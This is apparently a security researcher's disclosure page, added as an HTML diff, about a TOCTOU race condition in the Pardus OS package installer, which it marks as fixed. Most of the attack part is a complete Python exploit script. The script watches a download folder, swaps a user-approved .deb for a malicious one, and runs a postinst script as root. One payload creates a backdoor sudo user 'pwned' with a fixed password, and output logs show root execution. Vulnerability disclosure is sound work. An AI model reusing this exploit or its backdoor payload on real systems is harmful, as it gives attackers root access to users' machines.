@@ -1,0 +1,281 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; script-src 'self' 'unsafe-inline'; img-src 'self' data:; base-uri 'none'; form-action 'none'">
+<meta name="referrer" content="no-referrer">
+<title>1.4 TOCTOU Vulnerability in Pardus OS</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;background:#000;color:#c8c8c8;color-scheme:dark;font:15px/1.6 ui-monospace,"DejaVu Sans Mono",Menlo,Consolas,monospace}
+main{max-width:80ch;margin:0 auto;padding:28px 16px 48px}
+a{color:#e07272;text-decoration:none}
+a:hover,a:focus-visible{background:#e07272;color:#000;outline:none}
+nav{display:flex;justify-content:space-between;gap:12px;flex-wrap:wrap}
+hr{border:0;border-top:1px dashed #555;margin:22px 0}
+footer{color:#6d6d6d;text-align:center;font-size:13px}
+
+h1{font-size:20px;color:#fff;margin:0}
+h2{font-size:16px;color:#e07272;margin:28px 0 8px}
+.by{color:#6d6d6d;margin:4px 0 0}
+pre{background:#0e0e0e;border-left:3px solid #8b2e2e;padding:12px 14px;overflow-x:auto;font:13px/1.5 inherit;font-family:inherit}
+img{max-width:100%;height:auto}
+.pager{display:grid;grid-template-columns:1fr auto 1fr}
+.pager>:last-child{justify-self:end}
+.pager>:first-child{justify-self:start}
+
+.code-comment { color:#777; font-style:italic }
+.code-string { color:#9dc6a5 }
+.code-number { color:#d7ba7d }
+.code-keyword { color:#e07272; font-weight:bold }
+.code-type { color:#c8a0c8 }
+.code-function { color:#d6a76f }
+.code-command { color:#e07272; font-weight:bold }
+</style>
+<script src="../../codes.js" defer></script>
+</head>
+<body>
+<main>
+<h1>TOCTOU Vulnerability in Pardus OS</h1>
+<hr>
+<article>
+<p>Muhammed Efe (interr) Erdoğan <a href="mailto:erdoganefe400@gmail.com">erdoganefe400@gmail.com</a></p>
+<p>NOTE: The vulnerability is fixed in version 0.7.1. CVE link: <a href="https://www.cve.org/CVERecord?id=CVE-2026-115228" target="_blank">https://www.cve.org/CVERecord?id=CVE-2026-115228</a></p>
+<p>Pardus is a Linux-based operating system widely used in schools and government institutions in Türkiye. I want to explain my research on Pardus and what I have found. </p>
+<p>For this research, I decided to start with codes which work as root. Because a flaw in these codes can lead to critical vulnerabilities. Also, we found many poorly written codes in file-related parts of other Pardus applications we researched. So, I decided to research Pardus's package installer, and I found a serious vulnerability. <a href="https://github.com/pardus/pardus-package-installer" target="_blank">(https://github.com/pardus/pardus-package-installer)</a></p>
+<pre><code class="language-python">def start(self, debpackage):
+    self.errorlabel.set_visible(False)
+        self.errorlabel.set_text("")
+ 
+        if self.update_cache():
+            try:
+                self.package = aptdeb.DebPackage(debpackage)
+            except Exception as e:
+                print("{}".format(e))
+                self.debianpackage_errormsg = "{}".format(e)
+                return None
+            self.packagename = self.package.pkgname
+ 
+            self.firststatus = self.package.compare_to_version_in_cache()
+ 
+            self.installable = self.package.check()
+ 
+            try:
+                self.packageversion = self.package._sections["Version"]
+            except Exception as e:
+                print("{}".format(e))
+                self.packageversion = "-"
+ 
+            try:
+                self.packagedescription = self.package._sections["Description"]
+            except Exception as e:
+                print("{}".format(e))
+                self.packagedescription = ""
+            ...
+</code></pre>
+<p>The start function in MainWindow.py (the code given above) uses file path to show package name, version, description etc. to user. The information returned by the start function is displayed in UI later in code. When the user confirms the installation, the code reaches to the install_package function.</p>
+<pre><code class="language-python">self.command = ["/usr/bin/pkexec", os.path.dirname(os.path.abspath(__file__)) + "/Actions.py", "install", 
+self.debianpackage]
+
+self.pid = self.start_process(self.command)
+</code></pre>
+<p>This code in install_package function takes the file path and gives it to install function in Actions.py
+</p>
+<p>Let’s see how installing function is handled in Actions.py
+</p>
+<pre><code class="language-python">def install(debianpackage): 
+        subprocess.call(["apt", "install", debianpackage, "-yq", "-o", "APT::Status-Fd=2", "-o", 
+"Dpkg::Options::=--force-confnew"], env={**os.environ, 'DEBIAN_FRONTEND': 'noninteractive'})
+</code></pre>
+<p>When “apt install {debianpackage}” command gets executed by this code, apt tries to read the file path from the disk. The issue is that the code doesn’t check whether apt reads the same file which was displayed in UI before. In other words, there is no validation to verify that the path apt reads and debianpackage are the same.
+</p>
+<p>Because of this validation flaw, a TOCTOU (Time of Check to Time of Use) race condition arises. So, if a malicious code changes the .deb package after MainWindow.py works, apt will install the changed package, not the original one.
+</p>
+<p>The PoC scenario works like this:
+</p>
+<p>-> Creating two .deb packages. One of them is legit.deb and the other one is evil.deb
+</p>
+<p>-> Copying legit.deb to a new package named paket.deb, so we don’t change or broke the original one.</p>
+<p>-> Before opening the paket.deb file, this command gets executed:</p>
+<pre><code class="language-python">while inotifywait -e open -e access ~/paket.deb 2>/dev/null; do cp -f ~/ evil.deb ~/paket.deb; done</code></pre>
+<p>The goal is to watch the changes and accesses on .deb file with inotifywait. If the .deb file gets opened, the file gets changed with malicious .deb file. If everything goes as planned, apt installs the wrong package. And after testing it, PoC works and poc.txt file gets created. So, it’s time to write the exploit code. <a href="https://github.com/interr2/pardus-toctou-exploit" target="_blank">https://github.com/interr2/pardus-toctou-exploit</a></p>
+<pre><code class="language-python">import time
+import os
+import subprocess
+import argparse
+import shutil
+from watchdog.events import FileSystemEventHandler
+from watchdog.observers import Observer
+
+def log(message):
+    if verbose:
+        print(message)
+ 
+def fileOpened(event):
+    if not event.is_directory and event.src_path.endswith(".deb"):
+        print(f"[fileOpened] {event.src_path}")
+        exploit(event.src_path)
+ 
+def exploit(filePath):
+    if filePath in started:
+        log(f"[exploit] already started for {filePath}, skipping")
+        return
+    started.add(filePath)
+    log(f"[exploit] starting inofitywait loop for {filePath}")
+ 
+    subprocess.Popen(
+        f'while inotifywait -e open -e access "{filePath}" 2>/dev/null; do '
+        f'cp -f "{out}" "{filePath}"; done', shell=True
+    )
+ 
+def createExploitDeb(exploitPath, out, postinst):
+    log(f"[createExploitDeb] creating exploit.deb at {out}")
+    log(f"[createExploitDeb] exploitPath: {exploitPath}")
+    log(f"[createExploitDeb] postinst: {postinst}")
+ 
+    os.makedirs(f"{exploitPath}/DEBIAN", exist_ok=True)
+    with open(f"{exploitPath}/DEBIAN/control", "w") as deb:
+        deb.write(exploitContent)
+ 
+    with open(f"{exploitPath}/DEBIAN/postinst", "w") as deb:
+        deb.write(postinst)
+ 
+    os.chmod(f"{exploitPath}/DEBIAN/postinst", 0o755)
+    subprocess.run(["dpkg-deb", "--build", exploitPath, out], check=True)
+
+def clearJunks():
+    global cleaned
+    if cleaned:
+        return
+    cleaned = True
+ 
+    if os.path.isdir(exploitPath):
+        shutil.rmtree(exploitPath, ignore_errors=True)
+        print(f"[clearJunks] removed {exploitPath}")
+ 
+    if os.path.isfile(out):
+        try:
+            os.remove(out)
+        except OSError as e:
+            print(f"[clearJunks] could not remove {out}: {e}")
+
+if __name__== "__main__":
+    parser = argparse.ArgumentParser(description="Pardus TOCTOU Exploit")
+ 
+    parser.add_argument("--postinst", type=int, default=1, choices=[1, 2, 3],
+                        help="1: Create /tmp/poc.txt, 2: Create root user, 3: Custom (from --file)")
+    parser.add_argument("--path", default="/Downloads", help="Path to observe .deb files")
+    parser.add_argument("--exploit-path", default="/pkg", help="Path to build exploit deb")
+    parser.add_argument("--out", default="/exploit.deb", help="Name of exploit fie")
+    parser.add_argument("--file", default="/Downloads/exploit.txt", help="Custom exploit file for --postinst 3")
+    parser.add_argument("--verbose", action="store_true", help="Enable verbose mode")
+ 
+    args = parser.parse_args()
+ 
+    path = os.path.expanduser(f"~/{args.path.lstrip('/')}")
+    exploitPath = os.path.expanduser(f"~/{args.exploit_path.lstrip('/')}")
+    out = os.path.expanduser(f"~/{args.out.lstrip('/')}")
+    custom = os.path.expanduser(f"~/{args.file.lstrip('/')}")
+    verbose = args.verbose
+ 
+    cleaned = False
+ 
+    log(f"[main] path: {path}")
+    log(f"[main] exploitPath: {exploitPath}")
+    log(f"[main] out: {out}")
+    log(f"[main] custom: {custom}")
+ 
+    exploitContent = """Package: package-pkg
+Version: 1.0
+Architecture: all
+Maintainer: Linus
+Description: Default Package
+"""
+    exploitPostinst = ""
+    if args.postinst == 1:
+        exploitPostinst = """#!/bin/bash
+echo "EZZZZ: $(date) - user: $(whoami)" > /tmp/poc.txt
+chmod 600 /tmp/poc.txt
+exit 0
+"""
+ 
+    elif args.postinst == 2:
+        exploitPostinst = """#!/bin/bash
+id pwned >/dev/null 2>&1 || useradd -m -s /bin/bash pwned 2>/dev/null
+echo 'pwned:123456' | chpasswd 2>/dev/null
+usermod -aG sudo pwned 2>/dev/null || usermod -aG wheel pwned 2>/dev/null
+echo 'pwned ALL=(ALL) NOPASSWD:ALL' > /etc/sudoers.d/pwned
+chmod 440 /etc/sudoers.d/pwned
+echo "Created user pwned, password: 123456" >&2
+exit 0
+"""
+ 
+    elif args.postinst == 3:
+        if not os.path.isfile(custom):
+            parser.error(f"--postinst 3 requires --file (not found: {custom})")
+ 
+        with open(custom, "r") as c:
+            exploitPostinst = c.read()
+ 
+    started = set()
+ 
+    handler = FileSystemEventHandler()
+    handler.on_opened = fileOpened
+ 
+    createExploitDeb(exploitPath, out, exploitPostinst)
+ 
+    observer = Observer()
+    observer.schedule(handler, path, recursive=False)
+    observer.start()
+    print("Started")
+ 
+    try:
+        while True:
+            time.sleep(1)
+    except KeyboardInterrupt:
+        observer.stop()
+ 
+    observer.join()
+    clearJunks()
+</code></pre>
+<p>Firstly, createExploitDeb function creates malicious .deb package. Users can change that package’s name, content, and location. After that, code starts to watch the given folder path (default is /Downloads). If any .deb package triggers the fileOpened function, exploit works and changes the .deb package.</p>
+<p>So, I think it’s time to explain how malicious content gets executed. apt asks for root permission when it’s installing a package, and naturally the user gives permission. After changing .deb package with exploit, apt installs it with root permission. Here, the exploit is using postinst script to execute the malicious code with root. The best part is that we are changing the package after its details are displayed. So, the user still sees the original file details.</p>
+<p>There are 3 different types of postinst scripts. First one creates a poc.txt file at /tmp. This script looks like this after executing:</p>
+<pre><code class="language-cmd">efe@pardus:~$ sudo cat /tmp/poc.txt
+[sudo] password for efe:
+EZZZZ: Mon 07 Dec 2026 22:14:38 +03 - user: root
+</code></pre>
+<p>The second one creates a user named pwned, with password 123456. This script looks like this after executing:</p>
+<pre><code class="language-cmd">efe@pardus:~$ id pwned
+uid=1002(pwned) gid=1002(pwned) groups=1002(pwned),27(sudo)
+efe@pardus:~$ su - pwned
+Password: 
+pwned@pardus:~$ whoami
+pwned
+</code></pre>
+<p>Lastly, the third one executes a custom postinst script. This script can be edited with ––file argument. For example:</p>
+<pre><code>#!/bin/bash
+echo "Custom postinst ran at $(date) uid=$(id -u) user=$(whoami)" > /tmp/custom_poc.txt
+chmod 644 /tmp/custom_poc.txt
+exit 0
+</code></pre>
+<p>This script looks like that after executing:</p>
+<pre><code class="language-cmd">efe@pardus:~$ cat /tmp/custom_poc.txt
+Custom postinst ran at Tue 08 Dec 2026 10:42:42 +03 uid=0 user=root
+</code></pre>
+<p>Thanks for reading!</p>
+</article>
+<hr>
+<nav class="pager"><a id="prev" href="../1.3/">&lt; 1.3</a><a href="../1/">[ index ]</a><a id="next" href="../1.5/">1.5 &gt;</a></nav>
+</main>
+<script>
+if(location.protocol==='file:')document.querySelectorAll('a[href]:not([href^="http"])').forEach(function(a){a.setAttribute('href',a.getAttribute('href').replace(/\/(#.*)?$/,'/index.html$1'))});
+document.addEventListener('keydown',function(e){
+if(e.altKey||e.ctrlKey||e.metaKey||e.shiftKey)return;
+var id=e.key==='ArrowLeft'?'prev':e.key==='ArrowRight'?'next':null,a=id&&document.getElementById(id);
+if(a)location.href=a.href;
+});
+</script>
+</body>
+</html>
